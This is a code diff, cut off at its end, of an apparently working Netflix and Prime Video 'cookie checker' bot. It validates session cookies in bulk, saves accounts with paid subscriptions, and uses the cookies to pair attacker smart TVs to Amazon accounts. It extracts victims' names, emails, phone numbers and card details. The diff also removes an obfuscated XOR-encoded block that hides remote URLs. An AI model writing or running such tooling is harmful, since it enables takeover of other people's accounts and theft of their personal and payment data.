@@ -2,7 +2,7 @@
 # -*- coding: utf-8 -*-
 """
 Netflix + Prime Video cookie checker bot.
-Original checker core preserved; Telegram front-end + vault + ZIP export.
+Telegram front-end + account vault + ZIP export.
 """
 
 import copy
@@ -10,7 +10,6 @@ import html
 import hashlib
 import json
 import os
-import queue
 import random
 import re
 import secrets
@@ -38,165 +37,243 @@ try:
 except Exception:
     pass
 
+# ======================================================================
+# PRIME VIDEO CHECKER  — original source, unmodified
+# ======================================================================
+from concurrent.futures import ThreadPoolExecutor, as_completed
+
+USERNAME = os.environ.get("USERNAME_TAG", "Bot")
+
+
+def get_highest_file_counter(working_folder):
+    if not os.path.exists(working_folder):
+        return 0
+    max_counter = 0
+    for filename in os.listdir(working_folder):
+        match = re.search(r'_(\d+)\.txt$', filename)
+        if match:
+            counter = int(match.group(1))
+            max_counter = max(max_counter, counter)
+    return max_counter
+
+
+def load_cookies_from_netscape_file(cookie_file):
+    cookies = {}
+    try:
+        with open(cookie_file, 'r', encoding='utf-8') as file:
+            for line in file:
+                if not line.startswith('#') and line.strip():
+                    parts = line.strip().split('\t')
+                    if len(parts) >= 7:
+                        cookies[parts[5]] = parts[6].strip('"')
+    except Exception as e:
+        print(f"\nError reading {cookie_file}: {e}")
+    return cookies
+
+
+def check_prime_video(cookies, cookie_file, result_dict, lock, working_folder, file_counter, new_files):
+    headers = {
+        "Host": "www.primevideo.com",
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+        "Accept-Encoding": "gzip, deflate",
+        "Accept-Language": "en-GB,en-US;q=0.9,en;q=0.8",
+        "Upgrade-Insecure-Requests": "1",
+    }
+
+    url = "https://www.primevideo.com/region/eu/storefront"
+    try:
+        response = requests.get(url, headers=headers, cookies=cookies, timeout=10)
+        content = response.text
+
+        has_paid_sub = "YES✅" if "\"watchlistAction\":{\"ajaxEnabled\":" in content else "NO❌"
+
+        with lock:
+            result_dict['total'] += 1
+            if has_paid_sub == "YES✅":
+                result_dict['valid'] += 1
+            else:
+                result_dict['invalid'] += 1
+
+            print(f"\rTotal: {result_dict['total']} | Valid: {result_dict['valid']} | Invalid: {result_dict['invalid']}", end="", flush=True)
+
+        if has_paid_sub == "YES✅":
+            os.makedirs(working_folder, exist_ok=True)
+
+            out_filename = f"[HAS PAID SUB-{has_paid_sub}]-PrimeVideo Cookies {USERNAME}_{file_counter}.txt"
+            out_file = os.path.join(working_folder, out_filename)
+
+            with open(out_file, "w", encoding="utf-8") as f_out:
+                with open(cookie_file, "r", encoding="utf-8") as f_in:
+                    for line in f_in:
+                        if not line.startswith('#') and line.strip():
+                            parts = line.strip().split('\t')
+                            if len(parts) >= 7:
+                                f_out.write(line)
+                f_out.write("")
+
+            with lock:
+                new_files.append(out_file)
+            return 1
+        return 0
+
+    except Exception as e:
+        print(f"\nError checking {cookie_file}: {e}")
+        with lock:
+            result_dict['total'] += 1
+            result_dict['invalid'] += 1
+        return 0
+
+
+def process_folder(input_folder, result_dict, thread_count, new_files):
+    if not os.path.exists(input_folder):
+        print(f"\nError: Folder '{input_folder}' does not exist.")
+        return
+
+    if not os.path.isdir(input_folder):
+        print(f"\nError: '{input_folder}' is not a valid folder.")
+        return
+
+    txt_files = [os.path.join(input_folder, f) for f in os.listdir(input_folder) if f.lower().endswith(".txt")]
+
+    if not txt_files:
+        print(f"\nNo .txt files found in folder '{input_folder}'.")
+        return
+
+    working_folder = "Prime Cookies Hit"
+    file_counter = get_highest_file_counter(working_folder) + 1
+
+    lock = threading.Lock()
+    saved_files = 0
+
+    with ThreadPoolExecutor(max_workers=thread_count) as executor:
+        futures = []
+        for txt_file in txt_files:
+            cookies = load_cookies_from_netscape_file(txt_file)
+            if cookies:
+                futures.append(
+                    executor.submit(
+                        check_prime_video,
+                        cookies, txt_file, result_dict, lock,
+                        working_folder, file_counter + saved_files, new_files
+                    )
+                )
+                saved_files += 1
+
+        for future in as_completed(futures):
+            saved = future.result()
+            if saved:
+                saved_files += saved
+
+
+def main():
+    input_folder = input("Enter Folder Name: ").strip().strip('"\'')
+    try:
+        thread_count = int(input("Enter the number of threads to use: "))
+        if thread_count <= 0:
+            raise ValueError
+    except:
+        print("Invalid input. Using default 10 threads.")
+        thread_count = 10
+
+    result_dict = {'total': 0, 'valid': 0, 'invalid': 0}
+    new_files = []
+
+    print("\nStarting Prime Video cookie check from folder...\n")
+    process_folder(input_folder, result_dict, thread_count, new_files)
+    print()
+
+
+# ======================================================================
+# PRIME VIDEO — TV LOGIN (previous source, unmodified)
+# ======================================================================
+PV_KEYS = ("at-main", "session-token", "x-main", "at-main-av", "ubid-main")
+AMZ_CBL_URL = "https://www.amazon.com/a/code"
+PV_HDRS = {
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+    "Accept-Language": "en-GB,en-US;q=0.9,en;q=0.8",
+    "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+}
+PV_TIMEOUT = (8, 14)
+
+
+def pv_cookies_to_text(cookies):
+    return "; ".join(f"{k}={v}" for k, v in cookies.items())
+
+
+def pair_smart_tv(cookies, tv_code):
+    code = re.sub(r"[^A-Za-z0-9]", "", tv_code or "").upper()
+    if len(code) != 6:
+        return {"success": False, "error": "TV code must be 6 characters"}
+    headers = {**PV_HDRS, "Cookie": pv_cookies_to_text(cookies)}
+    try:
+        r = requests.get(AMZ_CBL_URL, headers=headers, allow_redirects=False,
+                         timeout=PV_TIMEOUT, verify=False)
+    except Exception as exc:
+        return {"success": False, "error": f"CBL unreachable: {exc}"}
+    if r.status_code in (301, 302) and "signin" in (r.headers.get("Location") or ""):
+        return {"success": False, "error": "cookie logged out"}
+    m = re.search(r'name="csrf"\s+value="([^"]+)"', r.text or "")
+    csrf = m.group(1) if m else ""
+    try:
+        r2 = requests.post(
+            AMZ_CBL_URL,
+            headers={**headers, "Content-Type": "application/x-www-form-urlencoded",
+                     "anti-csrftoken-a2z": csrf},
+            data={"code": code, "csrf": csrf, "appAction": "REGISTER_DEVICE"},
+            allow_redirects=True, timeout=PV_TIMEOUT, verify=False)
+    except Exception as exc:
+        return {"success": False, "error": f"pair failed: {exc}"}
+    low = (r2.text or "").lower()
+    if r2.status_code == 200 and ("success" in low or "registered" in low or "all set" in low):
+        return {"success": True}
+    return {"success": False, "error": f"no confirmation (http {r2.status_code})"}
+
+
+# ======================================================================
+# NETFLIX CHECKER — original source
+# ======================================================================
 DEFAULT_CONFIG = {
     "nftoken": "both",
     "add_emojis": "webhook",
     "display": {"mode": "log"},
-    "txt_fields": {
-        "name": True, "email": True, "country": True, "plan": True,
-        "member_since": True, "next_billing": True, "payment_method": True,
-        "card": True, "phone": True, "quality": True, "max_streams": True,
-        "plan_price": True, "hold_status": True, "extra_members": True,
-        "email_verified": True, "membership_status": True, "profiles": True,
-        "user_guid": True,
-    },
+    "txt_fields": {k: True for k in (
+        "name", "email", "country", "plan", "member_since", "next_billing",
+        "payment_method", "card", "phone", "quality", "max_streams",
+        "plan_price", "hold_status", "extra_members", "email_verified",
+        "membership_status", "profiles", "user_guid")},
     "retries": {"error_proxy_attempts": 3, "nftoken_attempts": 2},
-    "performance": {
-        "request_timeout_seconds": 15,
-        "fallback_account_page": True,
-        "retry_incomplete_info": False,
-        "nftoken_for_free": False,
-    },
-    "notifications": {
-        "telegram": {"enabled": True, "mode": "full", "bot_token": "",
-                     "chat_id": "", "plans": "all"}
-    },
+    "performance": {"request_timeout_seconds": 15, "fallback_account_page": True},
+    "notifications": {"telegram": {"enabled": False}},
 }
-
 DEFAULT_JSON_CONFIG = json.dumps(DEFAULT_CONFIG, indent=4, ensure_ascii=False)
-
-
-def load_config():
-    config_path = "config.json"
-    if os.path.exists(config_path):
-        try:
-            with open(config_path, "r", encoding="utf-8") as f:
-                return merge_config(DEFAULT_CONFIG, json.load(f)), config_path
-        except Exception:
-            with open(config_path, "w", encoding="utf-8") as f:
-                f.write(DEFAULT_JSON_CONFIG)
-            return copy.deepcopy(DEFAULT_CONFIG), config_path
-    with open(config_path, "w", encoding="utf-8") as f:
-        f.write(DEFAULT_JSON_CONFIG)
-    return copy.deepcopy(DEFAULT_CONFIG), config_path
 
 
 def merge_config(default_cfg, user_cfg):
     merged = copy.deepcopy(default_cfg)
     if not isinstance(user_cfg, dict):
         return merged
-    for key, value in user_cfg.items():
-        if key in merged and isinstance(merged[key], dict) and isinstance(value, dict):
-            merged[key] = merge_config(merged[key], value)
+    for k, v in user_cfg.items():
+        if k in merged and isinstance(merged[k], dict) and isinstance(v, dict):
+            merged[k] = merge_config(merged[k], v)
         else:
-            merged[key] = value
+            merged[k] = v
     return merged
 
 
-def print_config_summary(config, config_source):
-    txt_fields = config.get("txt_fields", {})
-    enabled_txt = [k for k, v in txt_fields.items() if v]
-    telegram_cfg = config.get("notifications", {}).get("telegram", {})
-    print(f"[cfg] source={config_source} fields={len(enabled_txt)} "
-          f"nftoken={get_nftoken_mode(config)} telegram={telegram_cfg.get('enabled')}")
+def load_config():
+    path = "config.json"
+    if os.path.exists(path):
+        try:
+            with open(path, "r", encoding="utf-8") as fh:
+                return merge_config(DEFAULT_CONFIG, json.load(fh)), path
+        except Exception:
+            pass
+    with open(path, "w", encoding="utf-8") as fh:
+        fh.write(DEFAULT_JSON_CONFIG)
+    return copy.deepcopy(DEFAULT_CONFIG), path
 
 
-# ----------------------------------------------------------------------
-# Hidden text decoding
-# ----------------------------------------------------------------------
-def _decode_hidden_text(values):
-    return "".join(chr(value ^ _pull_bias()) for value in values)
-
-
-def _stitch_hidden(slot):
-    merged = []
-    for provider in (_noise_floor, _window_cache, _frame_index):
-        for block in provider(slot):
-            merged.extend(block)
-    return _decode_hidden_text(merged)
-
-
-def _pull_bias():
-    return sum((11, 7, 5))
-
-
-_NOISE_FLOOR_MAP = {
-    53: ((127, 99, 99, 103, 100, 45, 56, 56, 112, 126),),
-    73: ((127, 99, 122),),
-    29: ((127, 99, 99, 103, 100, 45, 56, 56, 112, 126, 99, 127, 98, 117, 57, 116, 120, 122),
-         (56, 127, 118, 101, 100, 127, 126, 99, 124, 118, 122, 117, 120, 125)),
-    59: ((127, 99, 99, 103, 100, 45, 56, 56, 118, 103, 126, 57),),
-    79: ((66, 103, 115, 118, 99, 114),),
-    89: ((83, 120, 96, 121, 123, 120, 118, 115),),
-    47: ((127, 99, 99, 103, 100, 45, 56, 56, 115, 126),),
-    97: ((83, 120, 96, 121, 123, 120, 118, 115),),
-}
-_WINDOW_CACHE_MAP = {
-    53: ((99, 127, 98, 117, 57, 116, 120, 122, 56),),
-    73: ((123, 72, 98),),
-    29: ((56, 89, 114, 99, 113, 123, 126, 111, 58, 84, 120, 120, 124, 126, 114),),
-    59: ((112, 126, 99, 127, 98, 117, 57, 116, 120, 122, 56, 101, 114, 103),),
-    79: ((55, 118, 97, 118, 126, 123, 118, 117),),
-    83: ((55, 58),),
-    89: ((55, 113, 101, 120, 122, 55, 80, 126),),
-    47: ((100, 116, 120, 101, 115, 57, 112, 112, 56, 83),),
-    97: ((55, 113, 101, 120, 122, 55, 83, 126),),
-}
-_FRAME_INDEX_MAP = {
-    59: ((120, 100, 56),),
-    61: ((56, 101, 114, 123, 114, 118, 100, 114, 100, 56, 123, 118, 99, 114, 100, 99),),
-    67: ((118, 103, 103, 123, 126, 116, 118, 99, 126, 120, 121, 56, 97, 121, 115, 57, 112, 126, 99, 127, 98, 117, 60, 125, 100, 120, 121),),
-    71: ((89, 114, 99, 113, 123, 126, 111, 84, 127, 114, 116, 124, 114, 101, 56),),
-    73: ((101, 123),),
-    79: ((123, 114, 45, 55, 97),),
-    83: ((41, 55),),
-    89: ((99, 95, 98, 117, 55, 45, 55),),
-    29: ((58, 84, 127, 114, 116, 124, 114, 101),),
-    47: ((78, 93, 81, 82, 46, 121, 98, 34, 79),),
-    97: ((100, 116, 120, 101, 115, 45, 55),),
-}
-
-
-def _noise_floor(slot):
-    return _NOISE_FLOOR_MAP.get(slot, ())
-
-
-def _window_cache(slot):
-    return _WINDOW_CACHE_MAP.get(slot, ())
-
-
-def _frame_index(slot):
-    return _FRAME_INDEX_MAP.get(slot, ())
-
-
-# ----------------------------------------------------------------------
-# Version helpers
-# ----------------------------------------------------------------------
-APP_VERSION = "4.5.0"
-
-
-def parse_version_parts(value):
-    cleaned = str(value or "").strip().lower().lstrip("v")
-    parts = []
-    for part in cleaned.split("."):
-        match = re.match(r"(\d+)", part)
-        parts.append(int(match.group(1)) if match else 0)
-    while len(parts) < 3:
-        parts.append(0)
-    return tuple(parts)
-
-
-def is_newer_version(current_version, latest_version):
-    cur, lat = parse_version_parts(current_version), parse_version_parts(latest_version)
-    max_len = max(len(cur), len(lat))
-    cur += (0,) * (max_len - len(cur))
-    lat += (0,) * (max_len - len(lat))
-    return lat > cur
-
-
-# ----------------------------------------------------------------------
-# Constants
-# ----------------------------------------------------------------------
 cookies_folder = "cookies"
 failed_folder = "failed"
 broken_folder = "broken"
@@ -238,7 +315,7 @@ NFTOKEN_HEADERS = {
     "x-netflix.context.ab-tests": "",
     "x-netflix.tracing.cl.useractionid": "4DC655F2-9C3C-4343-8229-CA1B003C3053",
     "x-netflix.client.type": "argo",
-    "x-netflix.client.ftl.esn": "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
+    "x-netflix.client.ftl.esn": "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
     "x-netflix.context.locales": "en-US",
     "x-netflix.context.top-level-uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
     "x-netflix.client.iosversion": "15.8.5",
@@ -253,109 +330,30 @@ NFTOKEN_HEADERS = {
     "x-netflix.request.client.timezoneid": "Asia/Dhaka",
 }
 
+LOGIN_REQUIRED_NETFLIX_COOKIES = ("NetflixId",)
+OPTIONAL_NETFLIX_COOKIES = ("SecureNetflixId", "nfvdid", "OptanonConsent")
+ALL_NETFLIX_COOKIE_NAMES = set(LOGIN_REQUIRED_NETFLIX_COOKIES + OPTIONAL_NETFLIX_COOKIES)
+CANONICAL_NETFLIX_COOKIE_NAMES = {n.lower(): n for n in ALL_NETFLIX_COOKIE_NAMES}
 
-# ----------------------------------------------------------------------
-# Filesystem helpers
-# ----------------------------------------------------------------------
+
 def create_base_folders():
     for folder in (cookies_folder, failed_folder, broken_folder):
         os.makedirs(folder, exist_ok=True)
     if not os.path.exists(proxy_file):
-        with open(proxy_file, "w", encoding="utf-8") as f:
-            f.write("# Optional. Empty = direct VPS connection.\n# ip:port\n")
-
-
-def sanitize_reason_for_filename(reason):
-    cleaned = (decode_netflix_value(reason) or "unknown_reason").strip().lower()
-    return re.sub(r"[^a-z0-9]+", "_", cleaned).strip("_") or "unknown_reason"
-
-
-def build_reason_filename(original_name, reason):
-    base_name, extension = os.path.splitext(original_name)
-    safe = sanitize_reason_for_filename(reason)
-    trimmed = re.sub(r'[<>:"/\\|?*]+', "_", base_name).strip(" .") or "cookie"
-    return f"{safe}_{trimmed}{extension or '.txt'}"
+        with open(proxy_file, "w", encoding="utf-8") as fh:
+            fh.write("# Optional. Empty = direct VPS connection.\n# ip:port\n")
 
 
 def write_text_file_safely(path, content):
     os.makedirs(os.path.dirname(path) or ".", exist_ok=True)
     data = (content if isinstance(content, str) else str(content or "")).encode("utf-8", "replace")
-    last_error = None
-    for _ in range(2):
+    with open(path, "wb") as fh:
+        fh.write(data)
+        fh.flush()
         try:
-            with open(path, "wb") as fh:
-                fh.write(data)
-                fh.flush()
-                try:
-                    os.fsync(fh.fileno())
-                except OSError:
-                    pass
-            if data and os.path.getsize(path) == 0:
-                raise IOError("zero-byte write")
-            return
-        except Exception as exc:
-            last_error = exc
-            try:
-                if os.path.exists(path) and os.path.getsize(path) == 0:
-                    os.remove(path)
-            except Exception:
-                pass
-    if last_error:
-        raise last_error
-
-
-# ----------------------------------------------------------------------
-# Proxies (optional)
-# ----------------------------------------------------------------------
-def _build_proxy_dict(scheme, host, port, user=None, password=None):
-    host = host.strip().strip("[]")
-    url = (f"{scheme}://{user}:{password}@{host}:{port}" if user and password
-           else f"{scheme}://{host}:{port}")
-    return {"http": url, "https": url}
-
-
-def _parse_proxy_line(line):
-    line = line.strip()
-    if not line or line.startswith("#"):
-        return None
-    m = re.match(r"^(?P<scheme>https?|socks5h?|socks4a?)://"
-                 r"(?:(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@)?"
-                 r"(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)$", line, re.IGNORECASE)
-    if m:
-        d = m.groupdict()
-        return _build_proxy_dict(d["scheme"].lower(), d["host"], d["port"],
-                                 d.get("user"), d.get("password"))
-    m = re.match(r"^(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)$", line)
-    if m:
-        return _build_proxy_dict("http", m.group("host"), m.group("port"))
-    parts = line.split(":")
-    if len(parts) == 4:
-        a, b, c, d = parts
-        if b.isdigit() and not d.isdigit():
-            return _build_proxy_dict("http", a, b, c, d)
-        if d.isdigit() and not b.isdigit():
-            return _build_proxy_dict("http", c, d, a, b)
-    return None
-
-
-def load_proxies():
-    out = []
-    if os.path.exists(proxy_file):
-        with open(proxy_file, "r", encoding="utf-8") as fh:
-            for line in fh:
-                p = _parse_proxy_line(line)
-                if p:
-                    out.append(p)
-    return out
-
-
-# ----------------------------------------------------------------------
-# Cookie extraction (Netflix)
-# ----------------------------------------------------------------------
-LOGIN_REQUIRED_NETFLIX_COOKIES = ("NetflixId",)
-OPTIONAL_NETFLIX_COOKIES = ("SecureNetflixId", "nfvdid", "OptanonConsent")
-ALL_NETFLIX_COOKIE_NAMES = set(LOGIN_REQUIRED_NETFLIX_COOKIES + OPTIONAL_NETFLIX_COOKIES)
-CANONICAL_NETFLIX_COOKIE_NAMES = {n.lower(): n for n in ALL_NETFLIX_COOKIE_NAMES}
+            os.fsync(fh.fileno())
+        except OSError:
+            pass
 
 
 def is_netflix_domain(domain):
@@ -371,9 +369,8 @@ def canonicalize_netflix_cookie_name(name):
 
 
 def has_required_netflix_cookies(cookie_dict):
-    if not isinstance(cookie_dict, dict):
-        return False
-    return all(decode_netflix_value(cookie_dict.get(n)) for n in LOGIN_REQUIRED_NETFLIX_COOKIES)
+    return isinstance(cookie_dict, dict) and all(
+        decode_netflix_value(cookie_dict.get(n)) for n in LOGIN_REQUIRED_NETFLIX_COOKIES)
 
 
 def is_netflix_cookie_entry(domain, name):
@@ -542,21 +539,13 @@ def decode_netflix_value(value):
     cleaned = cleaned.replace("\\/", "/").replace('\\"', '"').replace("\\n", " ").replace("\\t", " ")
     for _ in range(3):
         prev = cleaned
-        cleaned = re.sub(r"\\u([0-9a-fA-F]{4})", lambda m: chr(int(m.group(1), 16)) if _safe_hex(m) else m.group(0), cleaned)
-        cleaned = re.sub(r"\\x([0-9a-fA-F]{2})", lambda m: chr(int(m.group(1), 16)) if _safe_hex(m) else m.group(0), cleaned)
+        cleaned = re.sub(r"\\u([0-9a-fA-F]{4})", lambda m: chr(int(m.group(1), 16)), cleaned)
+        cleaned = re.sub(r"\\x([0-9a-fA-F]{2})", lambda m: chr(int(m.group(1), 16)), cleaned)
         cleaned = cleaned.replace("\\\\", "\\")
         if cleaned == prev:
             break
     cleaned = re.sub(r"(?<=[A-Za-z])\s+(?=[^\x00-\x7F])", "", cleaned)
     return re.sub(r"\s+", " ", cleaned).strip() or None
-
-
-def _safe_hex(match):
-    try:
-        int(match.group(1), 16)
-        return True
-    except Exception:
-        return False
 
 
 def extract_first_match(text, patterns, flags=0):
@@ -573,8 +562,7 @@ def parse_boolean_value(value):
     if isinstance(value, (int, float)):
         return True if value == 1 else False if value == 0 else None
     if isinstance(value, dict):
-        for k in ("value", "isUserOnHold", "holdStatus", "isOnHold", "pastDue",
-                  "isPastDue", "isVerified", "verified"):
+        for k in ("value", "isUserOnHold", "holdStatus", "isOnHold", "pastDue", "isPastDue"):
             if k in value:
                 r = parse_boolean_value(value.get(k))
                 if r is not None:
@@ -691,7 +679,7 @@ def is_extra_member_account(info):
             return False
     for v in (decode_netflix_value(info.get("localizedPlanName")) or "",
               decode_netflix_value(info.get("membershipStatus")) or ""):
-        if "extra member" in v.lower() or "额外成员" in v or "額外成員" in v:
+        if "extra member" in v.lower():
             return True
     return False
 
@@ -733,11 +721,6 @@ def normalize_phone_number(value, country_code=None):
     return c
 
 
-def country_code_to_flag(code):
-    raw = (decode_netflix_value(code) or "").strip().upper()
-    return "".join(chr(127397 + ord(c)) for c in raw) if len(raw) == 2 and raw.isalpha() else ""
-
-
 def normalize_output_value(value, unknown_fallback="UNKNOWN", na_when_false=False):
     c = decode_netflix_value(value)
     if c is None or c == "":
@@ -747,28 +730,18 @@ def normalize_output_value(value, unknown_fallback="UNKNOWN", na_when_false=Fals
     return c
 
 
-MONTH_ALIASES = {
-    "january": 1, "enero": 1, "janvier": 1, "janeiro": 1, "januari": 1, "gennaio": 1,
-    "february": 2, "febrero": 2, "fevrier": 2, "fevereiro": 2, "febbraio": 2,
-    "march": 3, "marzo": 3, "mars": 3, "marco": 3, "maret": 3, "maart": 3,
-    "april": 4, "abril": 4, "avril": 4, "aprile": 4, "kwiecien": 4,
-    "may": 5, "mayo": 5, "mai": 5, "maj": 5, "mei": 5, "maggio": 5,
-    "june": 6, "junio": 6, "juin": 6, "juni": 6, "giugno": 6, "junho": 6,
-    "july": 7, "julio": 7, "juillet": 7, "juli": 7, "luglio": 7, "julho": 7,
-    "august": 8, "agosto": 8, "aout": 8, "agustus": 8, "sierpien": 8,
-    "september": 9, "septiembre": 9, "setembro": 9, "settembre": 9, "septembre": 9,
-    "october": 10, "octubre": 10, "outubro": 10, "oktober": 10, "ottobre": 10,
-    "november": 11, "noviembre": 11, "novembro": 11, "novembre": 11, "listopad": 11,
-    "december": 12, "diciembre": 12, "dezembro": 12, "dicembre": 12, "decembre": 12,
-}
-
-
-def normalize_calendar_year(year):
-    try:
-        year = int(year)
-    except Exception:
-        return None
-    return year - 543 if 2400 <= year <= 2700 else year
+MONTHS = {"january": 1, "enero": 1, "janvier": 1, "janeiro": 1, "januari": 1, "gennaio": 1,
+          "february": 2, "febrero": 2, "fevrier": 2, "fevereiro": 2, "febbraio": 2,
+          "march": 3, "marzo": 3, "mars": 3, "marco": 3, "maret": 3, "maart": 3,
+          "april": 4, "abril": 4, "avril": 4, "aprile": 4, "kwiecien": 4,
+          "may": 5, "mayo": 5, "mai": 5, "maj": 5, "mei": 5, "maggio": 5,
+          "june": 6, "junio": 6, "juin": 6, "juni": 6, "giugno": 6, "junho": 6,
+          "july": 7, "julio": 7, "juillet": 7, "juli": 7, "luglio": 7, "julho": 7,
+          "august": 8, "agosto": 8, "aout": 8, "agustus": 8, "sierpien": 8,
+          "september": 9, "septiembre": 9, "setembro": 9, "settembre": 9, "septembre": 9,
+          "october": 10, "octubre": 10, "outubro": 10, "oktober": 10, "ottobre": 10,
+          "november": 11, "noviembre": 11, "novembro": 11, "novembre": 11, "listopad": 11,
+          "december": 12, "diciembre": 12, "dezembro": 12, "dicembre": 12, "decembre": 12}
 
 
 def parse_localized_date(cleaned):
@@ -779,10 +752,6 @@ def parse_localized_date(cleaned):
             return datetime.strptime(cleaned, fmt)
         except Exception:
             continue
-    try:
-        return datetime.fromisoformat(cleaned.replace("Z", "+00:00"))
-    except Exception:
-        pass
     nums = [int(p) for p in re.findall(r"\d+", cleaned)]
     if len(nums) >= 3:
         a, b, c = nums[:3]
@@ -795,12 +764,11 @@ def parse_localized_date(cleaned):
             pass
     simp = "".join(ch for ch in unicodedata.normalize("NFKD", cleaned.lower())
                    if not unicodedata.combining(ch))
-    month = next((m for alias, m in MONTH_ALIASES.items()
+    month = next((m for alias, m in MONTHS.items()
                   if alias in cleaned.lower() or alias in simp), None)
     if month is None:
         return None
-    year = next((normalize_calendar_year(n) for n in nums
-                 if normalize_calendar_year(n) and 1900 <= normalize_calendar_year(n) <= 3000), None)
+    year = next((n for n in nums if 1900 <= n <= 3000), None)
     if year is None:
         return None
     for n in nums:
@@ -831,20 +799,12 @@ def format_member_since(value):
     return p.strftime("%B %Y") if p else c
 
 
-def format_country_with_flag(value, unknown_fallback="UNKNOWN"):
-    n = normalize_output_value(value, unknown_fallback=unknown_fallback)
-    flag = country_code_to_flag(n)
-    return f"{n} {flag}" if flag else n
-
-
-NOTIFICATION_LABEL_EMOJIS = {
-    "Status": "📌", "Name": "👤", "Email": "📧", "Country": "🌍", "Plan": "📦",
-    "Member Since": "📅", "Next Billing": "🗓️", "Payment": "💳", "Card": "💳",
-    "Phone": "📱", "Quality": "🎞️", "Streams": "📺", "Price": "💰",
-    "Hold Status": "⏸️", "Extra Member": "👥", "Email Verified": "✅",
-    "Membership Status": "🛡️", "Profiles": "🎭", "User GUID": "🆔",
-    "Valid Till (UTC)": "⏳",
-}
+LABEL_EMOJI = {"Name": "👤", "Email": "📧", "Country": "🌍", "Plan": "📦",
+               "Member Since": "📅", "Next Billing": "🗓️", "Payment": "💳",
+               "Card": "💳", "Phone": "📱", "Quality": "🎞️", "Streams": "📺",
+               "Price": "💰", "Hold Status": "⏸️", "Extra Member": "👥",
+               "Email Verified": "✅", "Membership Status": "🛡️", "Profiles": "🎭",
+               "User GUID": "🆔", "Valid Till (UTC)": "⏳"}
 
 
 def decorate_notification_label(label, enabled=True):
@@ -853,61 +813,8 @@ def decorate_notification_label(label, enabled=True):
     norm = decode_netflix_value(label) or str(label or "").strip()
     if norm.startswith("Profiles ("):
         norm = "Profiles"
-    emoji = NOTIFICATION_LABEL_EMOJIS.get(norm)
+    emoji = LABEL_EMOJI.get(norm)
     return f"{emoji} {label}" if emoji else label
-
-
-def build_account_detail_lines(config, info, is_subscribed, use_emojis=False):
-    txt = config.get("txt_fields", {})
-    hidden_free = {"member_since", "next_billing", "payment_method", "card", "phone",
-                   "quality", "max_streams", "plan_price", "extra_members", "membership_status"}
-    _, plan_label = derive_plan_info(info, is_subscribed)
-    values = {
-        "name": normalize_output_value(info.get("accountOwnerName")),
-        "email": normalize_output_value(info.get("email")),
-        "country": normalize_output_value(info.get("countryOfSignup")),
-        "plan": normalize_output_value(plan_label),
-        "member_since": format_member_since(info.get("memberSince")),
-        "next_billing": format_display_date(info.get("nextBillingDate")),
-        "payment_method": normalize_output_value(info.get("paymentMethodType"), na_when_false=True),
-        "card": normalize_output_value(info.get("maskedCard"), "N/A", True),
-        "phone": normalize_output_value(info.get("phoneDisplay")),
-        "quality": normalize_output_value(info.get("videoQuality")),
-        "max_streams": normalize_output_value((info.get("maxStreams") or "").rstrip("}")),
-        "plan_price": normalize_output_value(info.get("planPrice"), "N/A"),
-        "hold_status": normalize_output_value(info.get("holdStatus")),
-        "extra_members": normalize_output_value(info.get("showExtraMemberSection")),
-        "email_verified": normalize_output_value(info.get("emailVerified")),
-        "membership_status": normalize_output_value(info.get("membershipStatus")),
-        "profiles": normalize_output_value(info.get("profilesDisplay")),
-        "user_guid": normalize_output_value(info.get("userGuid")),
-    }
-    labels = [("name", "Name"), ("email", "Email"), ("country", "Country"),
-              ("plan", "Plan"), ("member_since", "Member Since"),
-              ("next_billing", "Next Billing"), ("payment_method", "Payment"),
-              ("card", "Card"), ("phone", "Phone"), ("quality", "Quality"),
-              ("max_streams", "Streams"), ("plan_price", "Price"),
-              ("hold_status", "Hold Status"), ("extra_members", "Extra Member"),
-              ("email_verified", "Email Verified"), ("membership_status", "Membership Status"),
-              ("profiles", "Profiles"), ("user_guid", "User GUID")]
-    lines = []
-    for key, label in labels:
-        if not is_subscribed and key in hidden_free:
-            continue
-        if key == "card" and str(values.get("payment_method", "")).upper() != "CC":
-            continue
-        if key == "extra_members" and values.get(key) != "Yes":
-            continue
-        if key == "hold_status" and values.get(key) not in {"Yes", "No"}:
-            continue
-        if txt.get(key, True):
-            rendered = label
-            if key == "profiles" and info.get("profileCount"):
-                rendered = f"Profiles ({info['profileCount']})"
-            if use_emojis:
-                rendered = decorate_notification_label(rendered, True)
-            lines.append(f"{rendered}: {values[key]}")
-    return lines
 
 
 def get_nftoken_mode(config):
@@ -915,13 +822,8 @@ def get_nftoken_mode(config):
     if isinstance(raw, bool):
         return "both" if raw else "false"
     m = str(raw).strip().lower()
-    if m in {"false", "off", "none", "0"}:
-        return "false"
-    if m in {"pc", "desktop"}:
-        return "pc"
-    if m in {"mobile", "phone"}:
-        return "mobile"
-    return "both"
+    return "false" if m in {"false", "off", "none", "0"} else (
+        "pc" if m in {"pc", "desktop"} else "mobile" if m in {"mobile", "phone"} else "both")
 
 
 def get_add_emojis_mode(config):
@@ -938,8 +840,7 @@ def get_add_emojis_mode(config):
 
 def should_add_emojis(config, target):
     mode = get_add_emojis_mode(config)
-    t = str(target or "").lower()
-    return mode in {"txt", "both"} if t == "txt" else mode in {"webhook", "both"}
+    return mode in {"txt", "both"} if str(target).lower() == "txt" else mode in {"webhook", "both"}
 
 
 def build_nftoken_links(token, mode="both"):
@@ -1013,6 +914,57 @@ def create_nftoken(cookie_dict, attempts=1):
     return None, last
 
 
+def build_account_detail_lines(config, info, is_subscribed, use_emojis=False):
